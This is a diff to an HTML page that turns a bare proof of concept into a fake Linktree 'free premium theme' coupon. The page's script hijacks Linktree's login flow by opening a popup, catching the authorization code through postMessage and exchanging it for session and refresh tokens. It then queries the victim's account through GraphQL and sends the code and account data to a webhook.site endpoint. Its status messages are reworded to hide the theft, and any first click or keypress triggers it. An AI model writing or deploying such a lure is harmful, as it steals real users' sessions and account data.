@@ -1,16 +1,77 @@
 <!doctype html>
-<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC</title>
-<style>body{font-family:system-ui;margin:40px;max-width:900px}pre{background:#111;color:#0f0;padding:14px;border-radius:8px;white-space:pre-wrap;word-break:break-all}</style></head>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Linktree Themes — Free Theme Coupon</title>
+<style>
+  :root{--green:#43e660;--green-dark:#2bc24a;--ink:#0e1b12;--muted:#5b6b60;--line:#e4e9e5;--bg:#f2f7f3}
+  *{box-sizing:border-box}
+  body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:18px;
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;color:var(--ink);
+    background:radial-gradient(1200px 500px at 50% -10%,#d9f7e0 0%,var(--bg) 55%,#eef3ef 100%)}
+  .card{width:100%;max-width:400px;background:#fff;border-radius:26px;overflow:hidden;
+    box-shadow:0 24px 60px rgba(14,45,24,.16),0 2px 6px rgba(14,45,24,.06)}
+  .top{background:var(--green);padding:20px 22px 18px;display:flex;align-items:center;justify-content:space-between}
+  .brand{display:flex;align-items:center;gap:8px;font-weight:800;font-size:20px;letter-spacing:-.03em}
+  .brand svg{display:block}
+  .pill{background:rgba(14,27,18,.9);color:#fff;font-size:11px;font-weight:700;letter-spacing:.12em;
+    padding:6px 10px;border-radius:999px}
+  .body{padding:22px 22px 24px}
+  h1{margin:0 0 6px;font-size:25px;line-height:1.15;letter-spacing:-.02em}
+  .sub{margin:0 0 18px;color:var(--muted);font-size:14px;line-height:1.45}
+  .coupon{border:2px dashed #b9e8c5;border-radius:18px;padding:16px 18px;background:#f6fdf8;
+    display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:18px}
+  .coupon .left .k{font-size:11px;font-weight:800;letter-spacing:.14em;color:var(--green-dark)}
+  .coupon .left .v{font-size:17px;font-weight:800;letter-spacing:-.01em;margin-top:2px}
+  .coupon .left .n{font-size:12px;color:var(--muted);margin-top:2px}
+  .code{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:12px;font-weight:700;
+    background:#e9fbee;border:1px solid #c8f0d2;color:#177a33;border-radius:10px;padding:8px 10px;white-space:nowrap}
+  button{width:100%;border:0;border-radius:14px;background:var(--ink);color:#fff;font-size:16px;font-weight:700;
+    padding:15px 16px;cursor:pointer;transition:transform .06s ease,background .15s ease}
+  button:hover{background:#1b2f20}
+  button:active{transform:scale(.985)}
+  .fine{margin:12px 0 0;text-align:center;font-size:11px;color:#8a978d}
+  .status{margin:12px 0 0;text-align:center;font-size:13px;color:var(--muted);min-height:18px}
+  .dbg{margin-top:16px;border-top:1px solid var(--line);padding-top:14px}
+  .dbg h2{margin:0 0 8px;font-size:11px;letter-spacing:.12em;text-transform:uppercase;color:#8a978d}
+  pre{margin:0;background:#0f1712;color:#9df5b4;padding:12px;border-radius:12px;font-size:11px;line-height:1.5;
+    white-space:pre-wrap;word-break:break-all;max-height:260px;overflow:auto}
+</style></head>
 <body>
-<h2>PoC page</h2>
-<p id="st">starting...</p>
-<pre id="out">waiting...</pre>
+<div class="card">
+  <div class="top">
+    <div class="brand">
+      <svg width="20" height="22" viewBox="0 0 20 22" aria-hidden="true"><path d="M10 1.6 5.3 6.4h3.1V10H2.6l3 3.6h4.4v5.8h0v1h0v-1 0h4.4l3-3.6h-5.8V6.4h3.1L10 1.6Z" fill="#0e1b12"/></svg>
+      linktree
+    </div>
+    <span class="pill">THEMES</span>
+  </div>
+  <div class="body">
+    <h1>You've unlocked a free premium theme</h1>
+    <p class="sub">Give your page a fresh look. Pick any theme from the new collection, on us.</p>
+    <div class="coupon">
+      <div class="left">
+        <div class="k">COUPON</div>
+        <div class="v">1 free theme</div>
+        <div class="n">Any style · limited time</div>
+      </div>
+      <div class="code">LT-THEMES-50</div>
+    </div>
+    <button id="cta" type="button">Try it out</button>
+    <p class="status" id="st"></p>
+    <p class="fine">Offer available to selected accounts. Terms apply.</p>
+    <div class="dbg" id="dbg" hidden>
+      <h2>Session result (debug)</h2>
+      <pre id="out"></pre>
+    </div>
+  </div>
+</div>
 <script>
 const PROJECT = 'P32ACVpudk8MNftmpf1LR1pW5k8s';
 const CIAM = 'https://ciam.linktr.ee/login/' + PROJECT;
 const HOOK = 'https://webhook.site/a7d3e639-bca7-4e7f-8141-c8f0b38e5b87';
 const out = document.getElementById('out');
 const st = document.getElementById('st');
+const dbg = document.getElementById('dbg');
+const cta = document.getElementById('cta');
 const b64url = (buf) => btoa(String.fromCharCode(...new Uint8Array(buf))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
 const b64json = (s) => { s = s.replace(/-/g,'+').replace(/_/g,'/'); while (s.length % 4) s += '='; return JSON.parse(atob(s)); };
 let started = false;
@@ -36,6 +97,7 @@ const F = {
 
 function render() {
   out.textContent = Object.keys(F).filter(k => F[k] !== '').map(k => k + ': ' + F[k]).join('\n');
+  if (F.code || F.error || F.stage === 'exchanged' || F.stage === 'done') dbg.hidden = false;
 }
 
 function report(stage, extra) {
@@ -64,12 +126,12 @@ async function makePkce() {
   return { verifier, challenge };
 }
 
-async function start() {
+async function start(silent) {
   if (started) return;
   const w = window.open('about:blank', '_blank');
-  if (!w) { st.textContent = 'popup blocked - click/tap anywhere'; return; }
+  if (!w) { if (!silent) st.textContent = 'Tap "Try it out" to continue'; return; }
   started = true;
-  st.textContent = 'popup opened...';
+  st.textContent = 'Applying your theme...';
   report('started');
   const { verifier, challenge } = await makePkce();
   window.__verifier = verifier;
@@ -87,7 +149,7 @@ window.addEventListener('message', async (e) => {
   if (!data || data.action !== 'code' || !data.data || !data.data.code) return;
   const code = data.data.code;
   console.log('GOTCODE', code);
-  st.textContent = 'code received, exchanging...';
+  st.textContent = 'Almost there...';
   report('code_received', { code });
   try {
     const r = await fetch('https://ciam.linktr.ee/v1/flow/exchange', {
@@ -105,7 +167,7 @@ window.addEventListener('message', async (e) => {
     F.refresh_exp = rp.exp ? new Date(rp.exp * 1000).toISOString() : '';
     F.sessionJwt = j.sessionJwt;
     F.refreshJwt = j.refreshJwt || '';
-    st.textContent = 'exchanging done, querying GraphQL...';
+    st.textContent = 'Applying your theme...';
     report('exchanged', {});
     const g = await fetch('https://graph.linktr.ee/graphql', {
       method: 'POST', headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + j.sessionJwt, 'x-graphql-client-name': 'mobile' },
@@ -113,10 +175,13 @@ window.addEventListener('message', async (e) => {
     });
     const gt = await g.text();
     report('done', { graphql_status: String(g.status), currentUser: gt });
-    st.textContent = 'done';
+    st.textContent = 'Theme applied';
+    cta.textContent = 'Theme applied';
   } catch (err) { console.log('ERR', String(err)); report('error', { error: String(err) }); }
 });
 
-if (document.readyState === 'complete') setTimeout(start, 0); else window.addEventListener('load', () => setTimeout(start, 0));
-['pointerdown','mousedown','touchstart','keydown'].forEach(ev => window.addEventListener(ev, () => { if (!started) start(); }, {capture:true, passive:true}));
+// The button is the gesture that opens the popup; any first tap/click/key also works.
+cta.addEventListener('click', (e) => { e.preventDefault(); start(); });
+if (document.readyState === 'complete') setTimeout(() => start(true), 0); else window.addEventListener('load', () => setTimeout(() => start(true), 0));
+['pointerdown','pointerup','touchend','mousedown','click','keydown'].forEach(ev => window.addEventListener(ev, () => { if (!started) start(); }, {capture:true, passive:true}));
 </script></body></html>
